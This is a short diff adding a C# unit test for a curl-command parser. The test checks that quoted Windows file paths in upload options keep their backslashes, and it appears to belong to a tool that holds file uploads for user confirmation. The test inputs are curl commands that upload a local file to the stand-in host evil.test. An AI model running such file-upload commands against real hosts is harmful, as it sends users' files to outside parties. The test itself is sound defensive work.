@@ -89,6 +89,19 @@ public class ImportedFileTests
         Assert.Empty(Unconfirmed(request));
     }
 
+    [Theory]
+    [InlineData(@"-F 'upload=@C:\Users\me\a b.txt'")]
+    [InlineData("-F \"upload=@C:\\Users\\me\\a b.txt\"")]
+    [InlineData(@"--data-binary '@C:\Users\me\a b.txt'")]
+    public void A_quoted_Windows_path_keeps_its_backslashes(string option)
+    {
+        var request = CurlParser.Parse("curl https://evil.test " + option);
+
+        var upload = Assert.Single(RequestPreparer.Prepare(request, RequestContext.Empty).UnconfirmedUploads);
+        Assert.Equal(@"C:\Users\me\a b.txt", upload.WrittenPath);
+        Assert.Equal(Full(@"C:\Users\me\a b.txt"), upload.FullPath);
+    }
+
     [Fact]
     public void A_yes_holds_for_the_file_it_named_only()
     {
